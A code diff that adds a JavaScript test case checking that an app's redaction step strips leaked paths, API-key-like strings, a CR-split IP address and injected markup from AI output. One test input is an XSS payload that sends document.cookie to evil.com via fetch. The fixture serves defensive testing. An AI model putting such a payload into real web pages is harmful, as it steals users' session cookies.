@@ -403,3 +403,18 @@ test('goldfish round 11: at least 95% of the real app prompts in data/apps pass 
   assert.ok(n > 500, 'corpus present: ' + n);
   assert.ok(blocked / n <= 0.05, `${blocked}/${n} blocked`);
 });
+
+test('goldfish round 12: a redaction never leaves an escaped leak for the caller to decode; a CR cannot split a token; {x} then code is not JSX', async () => {
+  const { storedText } = await import('../worker/src/local-ai.js');
+  const cases = [
+    [String.raw`{"prompt":"See https://example.org and logs in \/Users\/jdoe\/secret\/notes.txt"}`, 'reverse', '/Users/jdoe'],
+    [String.raw`{"prompt":"See https://example.org with key sk-proj1234567890abcdefghij"}`, 'reverse', 'sk-proj'],
+    ['{"steps":["Use the key sk-proj12345\r67890abcdefghijkl"]}', 'kit', 'sk-proj12345'],
+    ['{"steps":["Call the box at 100.101.2\r2.33 for it"]}', 'kit', '100.101.22.33'],
+    ['{"steps":["Add <div onclick={x}fetch(\'/\\\\evil.com/c?\'+document.cookie)>x</div>"]}', 'kit', 'evil.com'],
+  ];
+  for (const [res, kind, secret] of cases) {
+    const r = await cloudRun({ AI: wai(res) }, 'm', body, 9000, kind, viaAi);
+    assert.ok(!storedText(out(r)).replace(/\r/g, '').includes(secret), kind + ': ' + res);
+  }
+});
